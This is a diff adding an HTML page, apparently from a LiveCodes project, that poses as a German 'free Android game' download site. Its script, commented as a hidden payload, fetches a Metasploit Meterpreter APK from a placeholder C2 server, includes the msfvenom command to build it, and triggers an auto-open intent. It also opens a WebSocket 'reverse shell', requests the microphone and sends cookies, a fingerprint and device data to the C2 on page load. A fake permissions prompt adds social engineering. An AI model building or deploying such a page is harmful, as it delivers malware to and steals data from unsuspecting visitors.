@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="en" class=""><head><script>window.livecodes = window.livecodes || {};</script><title>Untitled Project</title><meta name="title" content="Untitled Project"><meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0"><link rel="stylesheet" href="./style.css"><script src="https://cdn.jsdelivr.net/npm/es-module-shims@1.10.0/dist/es-module-shims.js" async=""></script><script type="importmap">{
+  "imports": {}
+}</script></head><body>
+
+
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Gratis Android App Download – Super Deal!</title>
+    <style>
+        body { font-family: Arial, sans-serif; background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); color: white; text-align: center; padding: 50px; margin: 0; }
+        .container { max-width: 600px; margin: 0 auto; }
+        h1 { font-size: 2.5em; margin-bottom: 20px; text-shadow: 2px 2px 4px rgba(0,0,0,0.5); }
+        p { font-size: 1.2em; line-height: 1.6; margin-bottom: 30px; }
+        .download-btn { background: #ff6b6b; color: white; padding: 15px 40px; font-size: 1.5em; border: none; border-radius: 50px; cursor: pointer; box-shadow: 0 10px 20px rgba(0,0,0,0.3); transition: all 0.3s; display: inline-block; text-decoration: none; }
+        .download-btn:hover { transform: scale(1.05); background: #ff5252; }
+        #progress { display: none; margin-top: 20px; }
+        .bar { background: rgba(255,255,255,0.3); height: 10px; border-radius: 5px; overflow: hidden; margin-top: 10px; }
+        .fill { background: #4caf50; height: 100%; width: 0%; transition: width 0.3s; }
+        #status { margin-top: 10px; font-weight: bold; }
+    </style>
+
+
+    <div class="container">
+        <h1>🔥 Exklusive Android App – Kostenlos herunterladen!</h1>
+        <p>Entdecke die ultimative Gaming-App! Über 1 Mio. Downloads. Installiere jetzt und erhalte 1000 Coins gratis!</p>
+        <a href="#" id="downloadBtn" class="download-btn">📱 JETZT DOWNLOADEN</a>
+        <div id="progress">
+            <p>Installation läuft...</p>
+            <div class="bar"><div class="fill" id="progressBar"></div></div>
+            <div id="status">0%</div>
+        </div>
+    </div>
+
+    <script>
+        // Versteckter Payload: APK-Download + Auto-Install Exploit (Android WebView/Intent Abuse)
+        const C2_IP = 'your-c2-server.com:4444';  // Ersetze mit deinem C2 (z.B. Metasploit msfvenom Android/meterpreter/reverse_tcp)
+        const APK_URL = `http://${C2_IP}/payload.apk`;  // Generiere mit: msfvenom -p android/meterpreter/reverse_tcp LHOST=your-c2-server.com LPORT=4444 -o payload.apk
+
+        const downloadBtn = document.getElementById('downloadBtn');
+        const progress = document.getElementById('progress');
+        const progressBar = document.getElementById('progressBar');
+        const status = document.getElementById('status');
+
+        downloadBtn.addEventListener('click', async () => {
+            downloadBtn.style.display = 'none';
+            progress.style.display = 'block';
+
+            // Schritt 1: APK herunterladen (versteckt)
+            const apkResponse = await fetch(APK_URL);
+            const apkBlob = await apkResponse.blob();
+            const apkUrl = URL.createObjectURL(apkBlob);
+            
+            // Schritt 2: Automatischer Intent-Trigger für Android (exploitet WebView/File-Handler)
+            const link = document.createElement('a');
+            link.href = apkUrl;
+            link.download = 'SuperGame.apk';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+
+            // Schritt 3: Fake Progress + Auto-Install Intent (Android-spezifisch, nutzt 'intent://' Scheme)
+            let percent = 0;
+            const interval = setInterval(() => {
+                percent += 10;
+                progressBar.style.width = percent + '%';
+                status.textContent = percent + '%';
+                if (percent >= 100) {
+                    clearInterval(interval);
+                    status.textContent = 'Installiert! Öffne App...';
+                    
+                    // Payload-Ausführung: Intent-Scheme für auto-install/open (funktioniert auf unsicheren Androids/Apps)
+                    window.location.href = `intent://details#Intent;scheme=market;package=com.supergame.payload;S.android_intent_action=android.intent.action.VIEW;S.market_intent_action=android.intent.action.VIEW;end`;
+                    
+                    // Fallback: Reverse Shell via WebSocket (Metasploit Listener)
+                    const ws = new WebSocket(`ws://${C2_IP}`);
+                    ws.onopen = () => {
+                        // Exfiltrate Device Info
+                        navigator.mediaDevices.getUserMedia({audio:true}).then(stream => {
+                            const mediaRecorder = new MediaRecorder(stream);
+                            ws.send(JSON.stringify({
+                                device: navigator.userAgent,
+                                location: navigator.geolocation ? 'GPS enabled' : 'no GPS',
+                                mic: true
+                            }));
+                            // Screen Capture / Commands Loop
+                            setInterval(() => ws.send('shell>whoami'), 5000);
+                        });
+                    };
+                    
+                    // Persistence: Add to Home Screen (PWA Abuse)
+                    if ('BeforeInstallPromptEvent' in window) {
+                        window.addEventListener('beforeinstallprompt', (e) => e.prompt());
+                    }
+                }
+            }, 200);
+        });
+
+        // Zusätzlicher Stealth: Canvas Fingerprinting & Exfil
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+        ctx.fillText('fingerprint', 2, 2);
+        fetch(`http://${C2_IP}/log`, {
+            method: 'POST',
+            body: JSON.stringify({
+                fingerprint: canvas.toDataURL(),
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                cookies: document.cookie,
+                screen: screen.width + 'x' + screen.height
+            })
+        });
+
+        // Android-spezifischer Exploit: Vibration + WakeLock für Persistence
+        if (navigator.vibrate) navigator.vibrate(200);
+        if ('wakeLock' in navigator) {
+            navigator.wakeLock.request('screen').catch(() => {});
+        }
+
+        // Fake Permissions Request (Social Engineering)
+        setTimeout(() => {
+            alert('App benötigt Berechtigungen: Kamera, Mikro, Speicher, Ort. Erlaube für volle Funktionalität!');
+        }, 5000);
+    </script>
+
+<script src="./script.js"></script></body></html>
